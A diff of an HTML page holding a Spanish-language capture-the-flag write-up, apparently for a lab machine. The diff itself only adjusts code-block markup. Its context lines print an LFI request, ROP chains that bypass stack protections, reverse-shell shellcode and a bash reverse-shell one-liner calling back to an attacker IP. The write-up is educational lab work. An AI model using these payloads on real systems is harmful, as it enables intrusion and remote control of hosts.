@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -170,7 +169,7 @@ dev:x:1001:1001::/home/dev:/bin/ba</span><span class="ro">sh</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Si revisamos el archivo <code class="language-plaintext highlighter-rouge">index.php</code> nos encontramos con que deberia haber una <code class="language-plaintext highlighter-rouge">sanitización</code> para el LFI sin embargo desde <code class="language-plaintext highlighter-rouge">curl</code> aunque tenemos un <code class="language-plaintext highlighter-rouge">302</code> nos detenemos justo antes de la redireccion a <code class="language-plaintext highlighter-rouge">default.html</code> y podemos ver el contenido</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="ve">❯ curl </span><span class="p">-s </span><span class="am">"http://10.10.11.154/?page=index.php"</span><span class="p">
 &lt?php
 </span><span class="o">function </span><span class="no">sanitize_input</span><span class="p">($</span><span class="am">param</span><span class="p">) {
@@ -360,7 +359,7 @@ Thread 2.1 "activate_licens" received signal SIGSEGV, Segmentation fault.
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciemos un pequeño <code class="language-plaintext highlighter-rouge">script</code> en python importando algunas librerias que utilizaremos y definiendo el <code class="language-plaintext highlighter-rouge">offset</code>, ademas el <code class="language-plaintext highlighter-rouge">junk</code> que son <code class="language-plaintext highlighter-rouge">A's</code> por el offset</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">p64
 </span><span class="o">import </span><span class="p">requests</span>
@@ -427,19 +426,19 @@ junk </span><span class="o">= </span><span class="no">b</span><span class="s">"A
 </code></pre></div></div><br>
 
 <p class="plain-text">La tecnica que utilzaremos será usar <code class="language-plaintext highlighter-rouge">mprotect</code> para modificar los permisos de la <code class="language-plaintext highlighter-rouge">pila</code> y hacerla <code class="language-plaintext highlighter-rouge">ejecutable</code>, para despues poder ejecutar ahi nuestro <code class="language-plaintext highlighter-rouge">shellcode</code>, en el <a href="https://man7.org/linux/man-pages/man2/mprotect.2.html">manual</a> de mprotect podemos ver que esta función recibe 3 <code class="language-plaintext highlighter-rouge">argumentos</code>, el primer argumento es la dirección a la que queremos cambiarle los privilegios, esta será el stack, la segunda el tamaño del stack y la ultima el permiso donde <code class="language-plaintext highlighter-rouge">7</code> es igual a <code class="language-plaintext highlighter-rouge">rwx</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int </span><span class="na">mprotect</span><span class="p">(</span><span class="no">void </span><span class="o">*</span><span class="am">addr</span><span class="p">, </span><span class="na">size_t </span><span class="am">len</span><span class="p">, </span><span class="no">int </span><span class="am">prot</span><span class="p">);  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el archivo <code class="language-plaintext highlighter-rouge">maps</code> podemos ver las <code class="language-plaintext highlighter-rouge">direcciones</code> desde donde inicia hasta donde termina el <code class="language-plaintext highlighter-rouge">stack</code>, con ello obtenemos el primer argumento, para el segundo que es el <code class="language-plaintext highlighter-rouge">tamaño</code> podemos calculardo restandole la direccion de inicio a la de final</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">stack_start </span><span class="o">= </span><span class="mi">0x7ffe3ea7d000
 </span><span class="p">stack_end </span><span class="o">= </span><span class="mi">0x7ffe3ea9e000
 </span><span class="p">stack_size</span><span class="o"> = </span><span class="p">stack_end </span><span class="o">- </span><span class="p">stack_start</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Además en el archivo <code class="language-plaintext highlighter-rouge">maps</code> podemos tomar la dirección donde inicia <code class="language-plaintext highlighter-rouge">libc</code> en el proceso para tomarlo como <code class="language-plaintext highlighter-rouge">libc_base</code> para algunas operaciones mas adelante</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">libc_base</span><span class="o"> = </span><span class="mi">0x7f670e288000</span>
 </code></pre></div></div><br>
 
@@ -535,7 +534,7 @@ shellcode += b"\xe7\x52\x57\x48\x89\xe6\x0f\x05"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora simplemente lo definimos en el <code class="language-plaintext highlighter-rouge">script</code> de python para poder usarlo despues</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode </span><span class="o">=</span><span class="no">  b</span><span class="s">""</span><span class="p">
 shellcode </span><span class="o">+= </span><span class="no">b</span><span class="s">"</span><span class="mi">\x6a\x29\x58\x99\x6a\x02\x5f\x6a\x01\x5e\x0f</span><span class="s">"</span><span class="p">
 shellcode </span><span class="o">+= </span><span class="no">b</span><span class="s">"</span><span class="mi">\x05\x48\x97\x48\xb9\x02\x00\x01\xbb\x0a\x0a</span><span class="s">"</span><span class="p">
@@ -547,7 +546,7 @@ shellcode </span><span class="o">+= </span><span class="no">b</span><span class=
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestra cadena <code class="language-plaintext highlighter-rouge">rop</code> establecerá los argumentos para <code class="language-plaintext highlighter-rouge">mprotect</code> con el fin de que al llamarlo modifique los privilegios del stack a <code class="language-plaintext highlighter-rouge">7</code> o <code class="language-plaintext highlighter-rouge">rwx</code> para hacerlo ejecutable, luego con un <code class="language-plaintext highlighter-rouge">call</code> al registro <code class="language-plaintext highlighter-rouge">rsp</code> podremos ejecutar nuestro <code class="language-plaintext highlighter-rouge">shellcode</code> en la pila</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">payload  </span><span class="o">=</span><span class="no"> b</span><span class="s">""</span><span class="p">
 payload</span><span class="o"> +=</span><span class="p"> junk
 payload</span><span class="o"> +=</span><span class="p"> p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x26796</span><span class="p">)</span><span class="c1"> # pop rdi; ret;</span><span class="p">  
@@ -562,12 +561,12 @@ payload</span><span class="o"> +=</span><span class="p"> shellcode</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Luego de definir el <code class="language-plaintext highlighter-rouge">payload</code> en el script simplemente mediante una petición <code class="language-plaintext highlighter-rouge">POST</code> enviar el payload como archivo llamado <code class="language-plaintext highlighter-rouge">licensefile</code> a el php de la máquina victima</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">requests.post</span><span class="p">(</span><span class="s">"http://10.10.11.154/activate_license.php"</span><span class="p">, files</span><span class="o">=</span><span class="p">{</span><span class="s">"licensefile"</span><span class="p">: payload})  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El script final para ejecutar el <code class="language-plaintext highlighter-rouge">Buffer Overflow</code> utilizando la función <code class="language-plaintext highlighter-rouge">mprotect</code> para cambiar los permisos de la pila y hacerla <code class="language-plaintext highlighter-rouge">ejecutable</code> quedaria de la siguiente manera</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">p64
 </span><span class="o">import </span><span class="p">requests
@@ -629,7 +628,7 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 <br><h3 class="post-title">Buffer Overflow - writable</h3><br>
 
 <p class="plain-text">Otro metodo de explotarlo es usando una sección writable, pero antes necesitaremos obtener del <code class="language-plaintext highlighter-rouge">maps</code> para obtener la dirección base de <code class="language-plaintext highlighter-rouge">libc</code> para los gadgets</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">libc_base </span><span class="o">= </span><span class="mi">0x7f670e288000</span>
 </code></pre></div></div><br>
 
@@ -683,7 +682,7 @@ nth paddr           size vaddr          vsize perm type        name
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo que nos interesa es ejecutar un <code class="language-plaintext highlighter-rouge">oneliner</code> de bash el cual nos envie una reverse <code class="language-plaintext highlighter-rouge">shell</code>, por ahora lo definiremos y despues veremos como inyectarlo en el programa</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">command </span><span class="o">= </span><span class="no">b</span><span class="s">"bash -c 'bash -i >& /dev/tcp/10.10.14.10/443 0>&1'"</span>
 </code></pre></div></div><br>
 
@@ -715,13 +714,13 @@ nth paddr           size vaddr          vsize perm type        name
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciaremos el <code class="language-plaintext highlighter-rouge">payload</code> simplemente <code class="language-plaintext highlighter-rouge">junk</code> hasta antes de sobrescribir el retorno</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">payload </span><span class="o">=  </span><span class="no">b</span><span class="s">""
 </span><span class="p">payload </span><span class="o">+= </span><span class="p">junk</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mediante un bucle <code class="language-plaintext highlighter-rouge">for</code> cargaremos de <code class="language-plaintext highlighter-rouge">8</code> en <code class="language-plaintext highlighter-rouge">8</code> bytes del comando al registro <code class="language-plaintext highlighter-rouge">rsi</code> y guardaremos en <code class="language-plaintext highlighter-rouge">rdi</code> la dirección de <code class="language-plaintext highlighter-rouge">.data</code> con el offset necesario, luego al ejecutar el <code class="language-plaintext highlighter-rouge">mov</code> depositaremos los <code class="language-plaintext highlighter-rouge">8</code> bytes de la cadena en la sección <code class="language-plaintext highlighter-rouge">.data</code> asi que al terminar deberiamos tener todo el comando de bash en la sección <code class="language-plaintext highlighter-rouge">.data</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">for</span><span class="p"> i</span><span class="o"> in</span><span class="no"> range</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="no"> len</span><span class="p">(command), </span><span class="mi">8</span><span class="p">):
     payload</span><span class="o"> +=</span><span class="p"> p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x26796</span><span class="p">)</span><span class="c1">         # pop rdi; ret;</span><span class="p">
     payload</span><span class="o"> +=</span><span class="p"> p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x1be1a0</span><span class="o"> +</span><span class="p"> i)</span><span class="c1">    # .data</span><span class="p">
@@ -731,19 +730,19 @@ nth paddr           size vaddr          vsize perm type        name
 </code></pre></div></div><br>
 
 <p class="plain-text">Para terminar el payload en el registro <code class="language-plaintext highlighter-rouge">rdi</code> guardaremos la direccion de la seccion <code class="language-plaintext highlighter-rouge">.data</code> que contiene nuestro comando de bash, seguido de la funcion <code class="language-plaintext highlighter-rouge">system</code> que al leer el primer argumento de <code class="language-plaintext highlighter-rouge">rdi</code> ejecutara el oneliner y enviara la <code class="language-plaintext highlighter-rouge">revshell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">payload </span><span class="o">+= </span><span class="p">p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x026796</span><span class="p">)</span><span class="c1"> # pop rdi; ret;  </span><span class="p">
 payload </span><span class="o">+=</span><span class="p"> p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x1be1a0</span><span class="p">)</span><span class="c1"> # .data</span><span class="p">
 payload </span><span class="o">+=</span><span class="p"> p64(libc_base</span><span class="o"> +</span><span class="mi"> 0x048e50</span><span class="p">)</span><span class="c1"> # system()</span><span class="p"></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente enviamos la petición con el <code class="language-plaintext highlighter-rouge">payload</code> que hemos definido como licensefile</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">requests.post(</span><span class="s">"http://10.10.11.154/activate_license.php"</span><span class="p">, files</span><span class="o">=</span><span class="p">{</span><span class="s">"licensefile"</span><span class="p">: payload})  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Este script al ejecutarlo deberia explotar el <code class="language-plaintext highlighter-rouge">bof</code> remotamente y enviarnos la shell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">p64
 </span><span class="o">import </span><span class="p">requests
